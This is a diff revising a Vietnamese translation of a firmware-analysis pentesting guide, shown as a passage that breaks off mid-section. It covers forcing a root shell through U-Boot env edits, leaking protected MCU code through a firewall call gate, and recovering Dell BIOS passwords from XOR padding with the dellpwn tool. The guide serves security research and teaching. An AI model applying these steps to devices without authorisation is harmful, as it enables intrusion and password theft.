@@ -1,4 +1,4 @@
-# Phân tích Firmware
+# <span class="translation-source-anchor" id="firmware-analysis"></span>Phân tích firmware
 
 {{#include ../../banners/hacktricks-training.md}}
 
@@ -6,11 +6,11 @@
 ../../generic-methodologies-and-resources/pentesting-network/dds-rtps-security.md
 {{#endref}}
 
-## **Giới thiệu**
+## <span class="translation-source-anchor" id="introduction"></span>**Giới thiệu**
 
-### Tài nguyên liên quan
+### <span class="translation-source-anchor" id="related-resources"></span>Tài nguyên liên quan
 
-Để thu thập dữ liệu qua các giao diện phần cứng đang mở, xem [trích xuất firmware qua UART console](../hardware-hacking/uart.md#dumping-firmware-with-uart-console) và [trích xuất SPI flash](../hardware-hacking/spi.md#dumping-firmware-from-eeproms). Để ghi lại UART lặp lại được trong lúc khởi động, trước khi truy cập console, xem [cấp nguồn và thu thập dữ liệu bằng oscilloscope điều khiển qua SCPI](../hardware-hacking/uart.md#automating-boot-time-uart-capture-with-scpi).
+Để trích xuất firmware qua các giao tiếp phần cứng có thể truy cập, hãy xem [Trích xuất firmware qua UART có hỗ trợ bảng điều khiển](../hardware-hacking/uart.md#dumping-firmware-with-uart-console) và [Trích xuất dữ liệu từ bộ nhớ flash SPI](../hardware-hacking/spi.md#dumping-firmware-from-eeproms). Để ghi lại dữ liệu UART lặp lại được trong lúc khởi động, trước khi truy cập bảng điều khiển, hãy xem [Điều khiển nguồn bằng SCPI và thu thập dữ liệu bằng máy hiện sóng](../hardware-hacking/uart.md#automating-boot-time-uart-capture-with-scpi).
 
 {{#ref}}
 uefi-ifr-nvram-security-setting-patching.md
@@ -32,63 +32,63 @@ android-mediatek-secure-boot-bl2_ext-bypass-el3.md
 mediatek-xflash-carbonara-da2-hash-bypass.md
 {{#endref}}
 
-Firmware là phần mềm thiết yếu giúp thiết bị hoạt động chính xác bằng cách quản lý và hỗ trợ giao tiếp giữa các thành phần phần cứng với phần mềm mà người dùng tương tác. Firmware được lưu trong bộ nhớ cố định, đảm bảo thiết bị có thể truy cập các chỉ dẫn quan trọng ngay khi bật nguồn, từ đó khởi chạy hệ điều hành. Kiểm tra và có thể sửa đổi firmware là bước quan trọng để xác định các lỗ hổng bảo mật.<sup>[[2]](#references)[[3]](#references)</sup>
+Firmware là phần mềm thiết yếu giúp thiết bị hoạt động chính xác bằng cách quản lý và hỗ trợ giao tiếp giữa các thành phần phần cứng và phần mềm mà người dùng tương tác. Firmware được lưu trữ trong bộ nhớ cố định, đảm bảo thiết bị có thể truy cập các chỉ dẫn quan trọng ngay khi được bật nguồn, từ đó khởi chạy hệ điều hành. Kiểm tra và có thể sửa đổi firmware là một bước quan trọng để xác định các lỗ hổng bảo mật.<sup>[[2]](#references)[[3]](#references)</sup>
 
-## **Thu thập thông tin**
+## <span class="translation-source-anchor" id="gathering-information"></span>**Thu thập thông tin**
 
-**Thu thập thông tin** là bước đầu quan trọng để hiểu cấu tạo của thiết bị và các công nghệ mà thiết bị sử dụng. Quá trình này bao gồm việc thu thập dữ liệu về:
+**Thu thập thông tin** là bước khởi đầu quan trọng để tìm hiểu cấu tạo của thiết bị và các công nghệ mà thiết bị sử dụng. Quá trình này bao gồm thu thập dữ liệu về:
 
-- Kiến trúc CPU và hệ điều hành mà thiết bị chạy
-- Thông tin cụ thể về bootloader
-- Bố cục phần cứng và datasheet
-- Chỉ số codebase và vị trí mã nguồn
+- Kiến trúc CPU và hệ điều hành đang chạy
+- Thông tin cụ thể về bộ nạp khởi động
+- Bố trí phần cứng và các bảng dữ liệu
+- Số liệu về cơ sở mã và vị trí mã nguồn
 - Thư viện bên ngoài và loại giấy phép
-- Lịch sử cập nhật và chứng nhận quy định
+- Lịch sử cập nhật và chứng nhận theo quy định
 - Sơ đồ kiến trúc và luồng hoạt động
 - Đánh giá bảo mật và các lỗ hổng đã xác định
 
-Với mục đích này, các công cụ **open-source intelligence (OSINT)** rất hữu ích, cũng như việc phân tích mọi thành phần phần mềm mã nguồn mở hiện có thông qua quy trình rà soát thủ công và tự động. Các công cụ như [Coverity Scan](https://scan.coverity.com) và [Semmle’s LGTM](https://lgtm.com/#explore) cung cấp tính năng phân tích tĩnh miễn phí, có thể tận dụng để tìm các vấn đề tiềm ẩn.
+Để phục vụ mục đích này, các công cụ **tình báo nguồn mở (OSINT)** vô cùng hữu ích; việc phân tích các thành phần phần mềm nguồn mở hiện có thông qua quy trình rà soát thủ công và tự động cũng vậy. Các công cụ như [Coverity Scan](https://scan.coverity.com) và [LGTM của Semmle](https://lgtm.com/#explore) cung cấp khả năng phân tích tĩnh miễn phí, có thể tận dụng để tìm ra các vấn đề tiềm ẩn.
 
-## **Thu thập Firmware**
+## <span class="translation-source-anchor" id="acquiring-the-firmware"></span>**Thu thập firmware**
 
-Có thể thu thập firmware bằng nhiều cách khác nhau, mỗi cách có độ phức tạp riêng:
+Có thể thu thập firmware bằng nhiều cách khác nhau, mỗi cách có mức độ phức tạp riêng:
 
-- Lấy **trực tiếp** từ nguồn (nhà phát triển, nhà sản xuất)
-- **Build** theo hướng dẫn được cung cấp
+- **Trực tiếp** từ nguồn (nhà phát triển, nhà sản xuất)
+- **Tự xây dựng** theo hướng dẫn được cung cấp
 - **Tải xuống** từ các trang hỗ trợ chính thức
-- Sử dụng truy vấn **Google dork** để tìm các tệp firmware được lưu trữ
-- Truy cập trực tiếp **cloud storage** bằng các công cụ như [S3Scanner](https://github.com/sa7mon/S3Scanner)
-- Chặn **các bản cập nhật** bằng kỹ thuật man-in-the-middle
+- Sử dụng các truy vấn **Google dork** để tìm các tệp firmware được lưu trữ
+- Truy cập trực tiếp vào **dịch vụ lưu trữ đám mây** bằng các công cụ như [S3Scanner](https://github.com/sa7mon/S3Scanner)
+- Chặn **bản cập nhật** bằng các kỹ thuật trung gian (man-in-the-middle)
 - **Trích xuất** từ thiết bị qua các kết nối như **UART**, [**JTAG**](../hardware-hacking/jtag.md#halting-the-cpu-and-dumping-memoryflash) hoặc **PICit**
 - **Nghe lén** các yêu cầu cập nhật trong quá trình giao tiếp của thiết bị
-- Xác định và sử dụng **các endpoint cập nhật được hardcode**
-- **Dump** từ bootloader hoặc qua mạng
-- **Tháo và đọc** chip lưu trữ bằng công cụ phần cứng phù hợp, khi mọi cách khác đều thất bại
+- Xác định và sử dụng **các điểm cuối cập nhật được mã hóa cứng**
+- **Trích xuất bản dump** từ bootloader hoặc mạng
+- **Tháo và đọc** chip lưu trữ khi mọi cách khác đều thất bại, bằng các công cụ phần cứng phù hợp
 
-### Chỉ có log UART: buộc mở root shell qua U-Boot env trong flash
+### <span class="translation-source-anchor" id="uart-only-logs-force-a-root-shell-via-u-boot-env-in-flash"></span>Chỉ có nhật ký UART: buộc mở shell root qua biến môi trường U-Boot trong bộ nhớ flash
 
-Nếu UART RX bị bỏ qua (chỉ có log), bạn vẫn có thể buộc mở init shell bằng cách **chỉnh sửa blob môi trường U-Boot** ngoại tuyến:<sup>[[6]](#references)</sup>
+Nếu UART RX bị bỏ qua (chỉ có nhật ký), bạn vẫn có thể buộc mở shell init bằng cách **chỉnh sửa blob môi trường U-Boot** ngoại tuyến:<sup>[[6]](#references)</sup>
 
-1. Dump SPI flash bằng kẹp SOIC-8 và bộ nạp chương trình (3.3V):
+1. Trích xuất bộ nhớ flash SPI bằng kẹp SOIC-8 và bộ nạp (3.3V):
    ```bash
    flashrom -p ch341a_spi -r flash.bin
    ```
-2. Xác định phân vùng env của U-Boot, chỉnh sửa `bootargs` để thêm `init=/bin/sh`, rồi **tính lại CRC32 của U-Boot env** cho blob.
-3. Flash lại riêng phân vùng env rồi khởi động lại; shell sẽ xuất hiện trên UART.
+2. Xác định phân vùng môi trường U-Boot, chỉnh sửa `bootargs` để thêm `init=/bin/sh`, rồi **tính lại CRC32 của môi trường U-Boot** cho blob.
+3. Ghi lại chỉ phân vùng môi trường rồi khởi động lại; một shell sẽ xuất hiện trên UART.
 
-Cách này hữu ích trên các thiết bị nhúng có shell của bootloader bị vô hiệu hóa nhưng phân vùng env có thể ghi thông qua truy cập flash bên ngoài.
+Cách này hữu ích trên các thiết bị nhúng khi shell của bootloader bị vô hiệu hóa nhưng vẫn có thể ghi vào phân vùng môi trường thông qua quyền truy cập flash bên ngoài.
 
-### Tiết lộ mã được bảo vệ thông qua tác vụ sao chép của Firewall
+### <span class="translation-source-anchor" id="disclosing-protected-code-through-a-firewall-copy-task"></span>Tiết lộ mã được bảo vệ thông qua tác vụ sao chép của Firewall
 
-Một số MCU cho phép mã ứng dụng không được bảo vệ gọi đến gateway của vùng được bảo vệ thay vì đọc trực tiếp Flash được bảo vệ. Sau khi thực thi được mã ứng dụng, hãy kiểm tra từng tác vụ gateway như một primitive truyền dữ liệu bộ nhớ riêng biệt. Trong trường hợp Cypherock X1, call gate Firewall của STM32L4 nhận một tác vụ, con trỏ `data` bên ngoài, độ dài và `address` được bảo vệ. Một tác vụ ghi không từ chối con trỏ nguồn `data` trỏ vào Firewall Code. Bên gọi không thể đọc trực tiếp mã đó, nhưng chính gateway có thể sao chép mã vào bộ nhớ không mất dữ liệu được bảo vệ, nơi tác vụ đọc được phép có thể truy xuất.<sup>[[15]](#references)</sup>
+Một số MCU cho phép mã ứng dụng không được bảo vệ gọi đến một cổng trung gian của vùng được bảo vệ thay vì đọc trực tiếp Flash được bảo vệ. Sau khi thực thi được mã ứng dụng, hãy kiểm tra từng tác vụ cổng trung gian như một nguyên hàm truyền bộ nhớ riêng biệt. Trong trường hợp Cypherock X1, cổng gọi Firewall của STM32L4 chấp nhận một tác vụ, một con trỏ `data` bên ngoài, độ dài và một `address` được bảo vệ. Một tác vụ ghi đã không từ chối con trỏ nguồn `data` trỏ vào Code của Firewall. Bên gọi không thể đọc trực tiếp mã đó, nhưng chính cổng trung gian có thể sao chép mã vào bộ nhớ không mất dữ liệu được bảo vệ, nơi một tác vụ đọc được cho phép có thể truy xuất.<sup>[[15]](#references)</sup>
 
-Để tái hiện kiểu tiết lộ này, hãy xác định một trang lưu trữ được bảo vệ có thể ghi và có tác vụ đọc tương ứng, đặt nguồn ghi trỏ đến các địa chỉ mã được bảo vệ liên tiếp, rồi đọc lại các byte đã lưu tạm. Kiểm tra môi trường lưu trữ trước khi ghi lặp lại: trong trường hợp này đó là Flash, nên cần xóa trang trước khi tái sử dụng. Các nhà nghiên cứu dùng một routine để xóa và khôi phục nội dung Secure Data Storage hợp lệ, rồi lưu tạm mã trong phần dung lượng còn trống thay vì ghi đè dữ liệu ví. Cách này yêu cầu thực thi được mã trên MCU và có thể truy cập call gate; đây không phải là cách vượt qua kiểm soát đọc trực tiếp từ một host chưa xác thực.<sup>[[15]](#references)</sup>
+Để tái tạo kiểu tiết lộ này, hãy xác định một trang lưu trữ được bảo vệ có thể ghi và có tác vụ đọc tương ứng, đặt nguồn ghi lần lượt vào các địa chỉ mã được bảo vệ, rồi đọc lại các byte đã lưu tạm. Hãy kiểm tra phương tiện lưu trữ trước khi lặp lại thao tác ghi: trong trường hợp này đó là Flash, nên cần xóa trang trước khi sử dụng lại. Các nhà nghiên cứu đã sử dụng một quy trình xóa rồi khôi phục nội dung Secure Data Storage hợp lệ, sau đó lưu tạm mã vào phần dung lượng trống còn lại thay vì ghi đè lên dữ liệu ví. Việc này đòi hỏi thực thi mã trên MCU và có cổng gọi khả dụng; đây không phải là cách vượt qua xác thực để đọc trực tiếp từ một máy chủ chưa xác thực.<sup>[[15]](#references)</sup>
 
-Mã được khôi phục có thể làm lộ [các lỗ hổng về độ tin cậy trong cập nhật firmware và tính toàn vẹn khi khởi động](firmware-integrity.md#fragmented-update-state-and-writable-integrity-metadata).<sup>[[15]](#references)</sup>
+Mã khôi phục được có thể làm lộ ra [những lỗ hổng về độ tin cậy trong quy trình cập nhật chương trình cơ sở và tính toàn vẹn của quá trình khởi động](firmware-integrity.md#fragmented-update-state-and-writable-integrity-metadata).<sup>[[15]](#references)</sup>
 
-## Phân tích firmware
+## <span class="translation-source-anchor" id="analyzing-the-firmware"></span>Phân tích chương trình cơ sở
 
-Giờ đây bạn **đã có firmware**, cần trích xuất thông tin về nó để biết cách xử lý. Bạn có thể sử dụng các công cụ khác nhau sau đây:
+Giờ đây, khi bạn đã **có chương trình cơ sở**, bạn cần trích xuất thông tin về nó để biết cách xử lý. Một số công cụ bạn có thể dùng:
 
 ```bash
 file <bin>
@@ -99,57 +99,57 @@ hexdump -C <bin> | head # might find signatures in header
 fdisk -lu <bin> #lists a drives partition and filesystems if multiple
 ```
 
-Nếu không tìm thấy nhiều thông tin bằng các công cụ đó, hãy kiểm tra **entropy** của image bằng `binwalk -E <bin>`; nếu entropy thấp thì image có thể không được mã hóa. Nếu entropy cao thì image có thể đã được mã hóa (hoặc nén theo cách nào đó).
+Nếu không tìm được nhiều thông tin bằng các công cụ đó, hãy kiểm tra **entropy** của ảnh bằng `binwalk -E <bin>`. Entropy thấp nghĩa là ảnh có thể không được mã hóa. Entropy cao thì có khả năng ảnh đã được mã hóa (hoặc nén theo cách nào đó).
 
-Ngoài ra, bạn có thể dùng các công cụ này để trích xuất **các tệp được nhúng bên trong firmware**:
+Ngoài ra, bạn có thể dùng các công cụ sau để trích xuất **các tệp được nhúng trong chương trình cơ sở**:
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/basic-forensic-methodology/partitions-file-systems-carving/file-data-carving-recovery-tools.md
 {{#endref}}
 
-Hoặc dùng [**binvis.io**](https://binvis.io/#/) ([code](https://code.google.com/archive/p/binvis/)) để kiểm tra tệp.
+Hoặc dùng [**binvis.io**](https://binvis.io/#/) ([mã nguồn](https://code.google.com/archive/p/binvis/)) để kiểm tra tệp.
 
-### Tài nguyên hiển thị thô trong flash ngoài
+### <span class="translation-source-anchor" id="raw-display-assets-in-external-flash"></span>Tài nguyên hình ảnh thô trong bộ nhớ flash ngoài
 
-Bản dump SPI bên ngoài không nhất thiết là firmware thực thi của MCU. Với mục tiêu Cortex-M, hãy so sánh phần đầu của từng vùng code tiềm năng với memory map của thiết bị: vector table thông thường bắt đầu bằng một địa chỉ con trỏ stack SRAM hợp lý và địa chỉ reset-handler nằm trong vùng bộ nhớ thực thi. Việc không có vector table tại offset 0 không chứng minh rằng toàn bộ chip không có code; hãy kiểm tra các offset khác và cách bố trí boot. Nếu `binwalk` không tìm thấy container, hãy kiểm tra byte thô và đối chiếu các địa chỉ đọc flash từ một [bản capture SPI đã giải mã](../hardware-hacking/spi.md#reconstructing-spi-flash-reads-with-a-logic-analyzer) với các thao tác tải màn hình mới.<sup>[[14]](#references)</sup>
+Bản dump SPI bên ngoài không nhất thiết là chương trình cơ sở thực thi của MCU. Với mục tiêu Cortex-M, hãy so sánh phần đầu của từng vùng mã ứng viên với sơ đồ bộ nhớ của thiết bị: bảng vector thông thường bắt đầu bằng một con trỏ ngăn xếp SRAM hợp lý và địa chỉ trình xử lý đặt lại nằm trong bộ nhớ có thể thực thi. Chỉ riêng việc không có bảng vector ở offset 0 không chứng minh rằng toàn bộ chip không có mã; hãy kiểm tra các offset khác và cách bố trí khởi động. Nếu `binwalk` không tìm thấy vùng chứa nào, hãy kiểm tra các byte thô và đối chiếu địa chỉ đọc flash từ [bản ghi SPI đã giải mã](../hardware-hacking/spi.md#reconstructing-spi-flash-reads-with-a-logic-analyzer) với những thao tác tải màn hình mới.<sup>[[14]](#references)</sup>
 
-Với vùng chứa tài nguyên hiển thị, hãy thử các định dạng pixel và kích thước khác nhau thay vì mặc định đó là PNG/JPEG. Thiết bị được trích dẫn sử dụng các frame **80×160 RGB565 little-endian**: mỗi pixel chiếm hai byte, nên một frame có kích thước **25,600 byte** (25 KiB), không phải 24 kilobit. Một địa chỉ đọc flash đã giải mã xác định offset của tài nguyên màn hình; nhà nghiên cứu chuyển đổi một ảnh đã chuẩn bị bằng `ffmpeg -i bubo.jpg -pix_fmt rgb565le test.rgb`, thay thế tài nguyên có cùng kích thước trong bản dump gốc, ghi dữ liệu bằng `flashrom -p linux_spi:dev=/dev/spidev0.0 -w flashme.bin`, rồi xác nhận ảnh mới trên màn hình. Điều này chứng minh rằng *tài nguyên hiển thị bên ngoài* có thể ghi được, chứ không phải việc trích xuất hoặc flash lại firmware bên trong MCU. Hãy giữ bản dump gốc và xác minh kích thước, thứ tự byte, offset và độ dài dữ liệu thay thế trước khi ghi.<sup>[[14]](#references)</sup>
+Đối với vùng chứa tài nguyên màn hình, hãy thử các định dạng pixel và kích thước có thể có thay vì mặc định đó là PNG/JPEG. Thiết bị được đề cập sử dụng các khung hình **RGB565 little-endian 80×160** : với hai byte mỗi pixel, một khung hình có kích thước **25.600 byte** (25 KiB), chứ không phải 24 kilobit. Địa chỉ đọc flash đã giải mã xác định được offset của tài nguyên màn hình; nhà nghiên cứu chuyển đổi một hình ảnh đã chuẩn bị bằng `ffmpeg -i bubo.jpg -pix_fmt rgb565le test.rgb`, thay tài nguyên có cùng kích thước trong bản dump gốc, ghi dữ liệu bằng `flashrom -p linux_spi:dev=/dev/spidev0.0 -w flashme.bin`, rồi xác nhận hình ảnh mới trên màn hình. Điều này chứng minh rằng *các tài nguyên màn hình bên ngoài có thể ghi được*, chứ không phải việc trích xuất hoặc ghi lại chương trình cơ sở bên trong MCU. Hãy giữ lại bản dump gốc và xác minh kích thước, thứ tự byte, offset cùng độ dài dữ liệu thay thế trước khi ghi bất kỳ dữ liệu nào.<sup>[[14]](#references)</sup>
 
-### Phân tích flash vi sai và kho lưu trữ bí mật XOR có thể khôi phục
+### <span class="translation-source-anchor" id="differential-flash-analysis-and-recoverable-xor-secret-stores"></span>Phân tích flash sai khác và kho bí mật XOR có thể khôi phục
 
-Khi một thiết lập firmware không có định dạng lưu trữ được tài liệu hóa, trước tiên hãy đọc flash nhiều lần với cùng điều kiện, thay đổi **chính xác một** thiết lập, dump lại toàn bộ chip rồi so sánh các offset. Lặp lại thử nghiệm với các giá trị được kiểm soát sẽ giúp phân biệt thiết lập đó với bộ đếm và metadata ghi; những thay đổi xuất hiện ở offset mới thay vì ghi đè tại chỗ cho thấy kho lưu trữ chỉ ghi nối tiếp hoặc có cấu trúc log. Hãy giữ lại các mục đã xóa/đánh dấu tombstone vì byte payload của chúng có thể vẫn khôi phục được.<sup>[[12]](#references)[[13]](#references)</sup>
+Khi định dạng lưu trữ của một cài đặt chương trình cơ sở không được tài liệu hóa, trước tiên hãy thực hiện nhiều lần đọc flash tương ứng, chỉ thay đổi **duy nhất một** cài đặt, dump lại toàn bộ chip rồi so sánh các offset. Lặp lại thử nghiệm với các giá trị được kiểm soát sẽ giúp phân biệt cài đặt đó với bộ đếm và siêu dữ liệu ghi; các thay đổi xuất hiện ở offset mới thay vì tại chỗ cho thấy kho lưu trữ chỉ ghi nối thêm hoặc có cấu trúc dạng nhật ký. Hãy giữ lại các mục đã xóa/đánh dấu xóa vì byte dữ liệu của chúng có thể vẫn khôi phục được.<sup>[[12]](#references)[[13]](#references)</sup>
 
 ```bash
 sha256sum baseline-1.bin baseline-2.bin baseline-3.bin
 cmp -l baseline-1.bin changed.bin
 ```
 
-Sau khi xác định được vùng này, hãy trích xuất các mô-đun firmware bằng những công cụ như `binwalk`, rồi reverse-engineer writer/validator trong Ghidra. Xác nhận ranh giới trường, padding, cách đánh chỉ mục key và cách dẫn xuất key trong code thay vì chỉ suy đoán scheme từ các mẫu ciphertext.<sup>[[12]](#references)</sup>
+Sau khi xác định được vùng cần tìm, hãy trích xuất các mô-đun chương trình cơ sở bằng những công cụ như `binwalk`, rồi dịch ngược phần ghi/xác thực bằng Ghidra. Hãy xác nhận ranh giới trường, phần đệm, cách lập chỉ mục khóa và cách dẫn xuất khóa trong mã, thay vì chỉ suy đoán cơ chế từ các mẫu bản mã.<sup>[[12]](#references)</sup>
 
-#### Khôi phục key từ zero padding được mã hóa
+#### <span class="translation-source-anchor" id="recover-keys-from-encrypted-zero-padding"></span>Khôi phục khóa từ phần đệm số 0 đã mã hóa
 
-Như mô tả trong [mã hóa dựa trên XOR](../../crypto/symmetric/#xor-based-encryption), plaintext đã biết sẽ làm lộ các byte keystream tại cùng offset. Trường có kích thước cố định đặc biệt dễ bị lộ khi zero padding của nó phủ mọi chỉ mục của một key XOR lặp lại: padding đã mã hóa sẽ tiết lộ trực tiếp các byte key đó vì `0x00 XOR key_byte = key_byte`. Nếu mọi chỉ mục key đều được phủ, hãy tái tạo key từ phần cuối ciphertext rồi giải mã các byte có dữ liệu.<sup>[[12]](#references)</sup>
+Như mô tả trong [Mã hóa dựa trên XOR](../../crypto/symmetric/#xor-based-encryption), bản rõ đã biết cho biết các byte dòng khóa tại cùng độ lệch. Trường có kích thước cố định đặc biệt dễ bị lộ khi phần đệm bằng 0 trải dài qua mọi chỉ số của khóa XOR lặp lại: phần đệm đã mã hóa trực tiếp tiết lộ các byte khóa đó vì `0x00 XOR key_byte = key_byte`. Nếu mọi chỉ số khóa đều được bao phủ, hãy khôi phục khóa từ phần cuối bản mã rồi giải mã các byte có dữ liệu.<sup>[[12]](#references)</sup>
 
-Định dạng DVAR BIOS-password dễ bị tấn công của Dell là một ví dụ cụ thể: byte `0` của trường 32 byte là plaintext, còn các byte `1..31` sử dụng key 20 byte lặp lại.<sup>[[12]](#references)</sup>
+Định dạng mật khẩu BIOS DVAR dễ bị tấn công của Dell là một ví dụ cụ thể: byte `0` trong trường 32 byte là bản rõ, còn các byte `1..31` sử dụng khóa lặp dài 20 byte.<sup>[[12]](#references)</sup>
 
 ```text
 stored[0] = password[0]
 stored[i] = password[i] XOR key[(i - 1) mod 20]  # i = 1..31
 ```
 
-Với độ dài mật khẩu `L`, các vị trí `L..31` đều bằng 0 trước khi XOR. Khi `L <= 12`, các vị trí này bao phủ mọi chỉ số khóa, nên có thể khôi phục toàn bộ khóa và mật khẩu mà không cần brute force:<sup>[[12]](#references)</sup>
+Với độ dài mật khẩu `L`, các vị trí `L..31` là số không trước khi XOR. Khi `L <= 12`, các vị trí đó bao phủ mọi chỉ số khóa, do đó có thể khôi phục toàn bộ khóa và mật khẩu mà không cần vét cạn:<sup>[[12]](#references)</sup>
 
 ```text
 key[(i - 1) mod 20] = stored[i]                  # padding positions
 password[i] = stored[i] XOR key[(i - 1) mod 20] # populated positions
 ```
 
-#### Trích xuất khóa từ các bản ghi lịch sử
+#### <span class="translation-source-anchor" id="lift-keys-from-historical-records"></span>Trích xuất khóa từ hồ sơ lưu trữ
 
-Không phân tích từng bản ghi một cách độc lập. Khóa DVAR được tạo gần đúng theo công thức `modified_md5(device_seed || variable_GUID || password[0])`: device seed và GUID là cố định, còn đầu vào duy nhất phụ thuộc vào password là byte đầu tiên ở dạng rõ. Do đó, mỗi thiết bị có tối đa 256 khóa và các bản ghi bắt đầu bằng cùng một byte sẽ dùng chung khóa. Nhóm các bản ghi đang hoạt động và đã xóa theo byte đó; một bản ghi lịch sử ngắn có thể làm lộ toàn bộ khóa thông qua phần đệm, rồi dùng khóa đó để giải mã một bản ghi hiện tại dài hơn mà phần đệm của chính nó không đủ. Vì vậy, việc xoay vòng password có thể làm tăng mức độ lộ lọt khi ciphertext cũ được đánh dấu là đã xóa thay vì bị xóa hoàn toàn.<sup>[[12]](#references)</sup>
+Đừng phân tích từng bản ghi riêng lẻ. Khóa DVAR được tạo gần đúng theo công thức `modified_md5(device_seed || variable_GUID || password[0])`: seed thiết bị và GUID là cố định, còn đầu vào duy nhất phụ thuộc vào mật khẩu là byte đầu tiên ở dạng rõ. Điều này tạo ra tối đa 256 khóa cho mỗi thiết bị, và các bản ghi bắt đầu bằng cùng một byte sẽ dùng chung khóa. Hãy nhóm các bản ghi đang hoạt động và đã xóa theo byte đó; một bản ghi cũ ngắn có thể làm lộ toàn bộ khóa qua phần đệm và giải mã một bản ghi hiện tại dài hơn, dù phần đệm của chính bản ghi đó không đủ. Do đó, việc thay đổi mật khẩu có thể làm tăng mức độ lộ lọt nếu bản mã cũ chỉ được đánh dấu xóa thay vì xóa hẳn.<sup>[[12]](#references)</sup>
 
-Công cụ [`dellpwn`](https://github.com/R3n5k1/dellpwn) xác định DVAR, xác thực các bản ghi ứng viên, khôi phục password và có thể hiển thị byte thô được lưu trữ/byte khóa. Hãy build công cụ từ một bản checkout và quét một flash image đã được xác minh như sau:<sup>[[13]](#references)</sup>
+Công cụ [`dellpwn`](https://github.com/R3n5k1/dellpwn) định vị DVAR, xác thực các bản ghi ứng viên, khôi phục mật khẩu và có thể hiển thị các byte thô đã lưu/byte khóa. Hãy tạo bản dựng từ một bản checkout rồi quét ảnh flash đã xác minh như sau:<sup>[[13]](#references)</sup>
 
 ```bash
 cargo install --path .
@@ -157,18 +157,18 @@ dellpwn scan dump.bin --raw
 dellpwn scan dump.bin --partial  # include uncertain recoveries
 ```
 
-Với các parser tùy chỉnh, hãy loại bỏ kết quả dương tính giả bằng cách kiểm tra cấu trúc bản ghi, giới hạn ký tự có thể in, zero-padding, entropy khóa và tính nhất quán tại vị trí khóa quay vòng. Nếu các dump lặp lại cho thấy một số bit thay đổi thưa thớt sau mỗi lần ghi, hãy liệt kê các mask quan sát được và xếp hạng các phương án hiệu chỉnh dựa trên những ràng buộc này, nhưng hãy báo cáo các ký tự chưa xác định thay vì trình bày kết quả suy đoán như thể đã khôi phục chính xác.<sup>[[12]](#references)</sup>
+Với các bộ phân tích cú pháp tùy chỉnh, hãy loại bỏ kết quả dương tính giả dựa trên cấu trúc bản ghi, các ràng buộc về ký tự in được, kiểm tra phần đệm bằng không, entropy khóa và tính nhất quán tại vị trí khóa lặp vòng. Nếu các bản dump lặp lại cho thấy một số ít bit bị lật theo từng lần ghi, hãy liệt kê các mặt nạ đã quan sát được và xếp hạng các phương án hiệu chỉnh bằng những ràng buộc này; tuy nhiên, hãy báo cáo các ký tự chưa xác định thay vì trình bày kết quả theo heuristic như thể đó là khôi phục chính xác.<sup>[[12]](#references)</sup>
 
-Các trình xác minh mật khẩu nên lưu hash một chiều có salt và qua nhiều vòng lặp thay vì ciphertext có thể đảo ngược; các kho lưu trữ dạng log cũng nên xóa an toàn dữ liệu bí mật đã bị thay thế.<sup>[[12]](#references)</sup>
+Trình xác thực mật khẩu nên lưu hàm băm một chiều có salt và được lặp nhiều lần thay vì bản mã có thể đảo ngược; các kho lưu trữ dạng log nên xóa an toàn dữ liệu bí mật đã bị thay thế.<sup>[[12]](#references)</sup>
 
-### Lấy Filesystem
+### <span class="translation-source-anchor" id="getting-the-filesystem"></span>Lấy hệ thống tệp
 
-Với các công cụ đã đề cập trước đó như `binwalk -ev <bin>`, bạn hẳn đã có thể **trích xuất filesystem**.\
-Binwalk thường trích xuất filesystem vào **thư mục được đặt tên theo loại filesystem**, thường là một trong những loại sau: squashfs, ubifs, romfs, rootfs, jffs2, yaffs2, cramfs, initramfs.
+Với các công cụ đã được bình luận trước đó như `binwalk -ev <bin>`, bạn hẳn đã có thể **trích xuất hệ thống tệp**.\
+Binwalk thường trích xuất vào bên trong một **thư mục được đặt tên theo loại hệ thống tệp**, thường là một trong những loại sau: squashfs, ubifs, romfs, rootfs, jffs2, yaffs2, cramfs, initramfs.
 
-#### Trích xuất Filesystem thủ công
+#### <span class="translation-source-anchor" id="manual-filesystem-extraction"></span>Trích xuất hệ thống tệp thủ công
 
-Đôi khi, binwalk **không có byte magic của filesystem trong các chữ ký của nó**. Trong những trường hợp này, hãy dùng binwalk để **tìm offset của filesystem và trích xuất filesystem đã nén** khỏi binary, rồi **trích xuất filesystem thủ công** theo loại của nó bằng các bước bên dưới.
+Đôi khi, binwalk **không có byte ma thuật của hệ thống tệp trong các chữ ký**. Trong những trường hợp này, hãy dùng binwalk để **tìm độ lệch của hệ thống tệp và tách phần hệ thống tệp đã nén** khỏi tệp nhị phân, rồi **trích xuất thủ công** hệ thống tệp theo loại của nó bằng các bước bên dưới.
 
 ```
 $ binwalk DIR850L_REVB.bin
@@ -182,7 +182,7 @@ DECIMAL HEXADECIMAL DESCRIPTION
 1704084 0x1A0094 Squashfs filesystem, little endian, version 4.0, compression:lzma, size: 8256900 bytes, 2688 inodes, blocksize: 131072 bytes, created: 2016-07-12 02:28:41
 ```
 
-Chạy **lệnh dd** sau để trích xuất hệ thống tệp Squashfs.
+Chạy **lệnh dd** sau để tách hệ thống tệp Squashfs.
 
 ```
 $ dd if=DIR850L_REVB.bin bs=1 skip=1704084 of=dir.squashfs
@@ -212,19 +212,19 @@ Sau đó, các tệp sẽ nằm trong thư mục "`squashfs-root`".
 
 `$ jefferson rootfsfile.jffs2`
 
-- Đối với hệ thống tệp ubifs dùng NAND flash
+- Dành cho hệ thống tệp ubifs sử dụng bộ nhớ flash NAND
 
 `$ ubireader_extract_images -u UBI -s <start_offset> <bin>`
 
 `$ ubidump.py <bin>`
 
-### Tái dựng hệ thống tệp gốc nhúng được chia thành nhiều phần
+### <span class="translation-source-anchor" id="reconstructing-split-embedded-root-filesystems"></span>Tái dựng hệ thống tệp gốc nhúng bị chia tách
 
-Nếu một bản dump eMMC/SSD thô chứa header hệ thống tệp hợp lệ nhưng các offset metadata vượt quá phân vùng danh định, đừng vội kết luận rằng dữ liệu đã bị hỏng. Mã khởi động nhúng có thể dùng Device Mapper để ghép thiết bị gốc thực tế từ nhiều vùng vật lý, nên việc trích xuất một phân vùng GPT chỉ tạo ra phần đầu tiên.<sup>[[9]](#references)</sup>
+Nếu bản dump eMMC/SSD thô chứa tiêu đề hệ thống tệp hợp lệ nhưng các độ lệch siêu dữ liệu vượt quá phân vùng danh định, đừng vội kết luận dữ liệu bị hỏng. Mã khởi động nhúng có thể dùng Device Mapper để ghép thiết bị gốc thực tế từ nhiều dải vật lý, vì vậy việc trích xuất một phân vùng GPT chỉ tạo ra phân đoạn đầu tiên.<sup>[[9]](#references)</sup>
 
-#### Phân loại sơ bộ toàn bộ ảnh đĩa
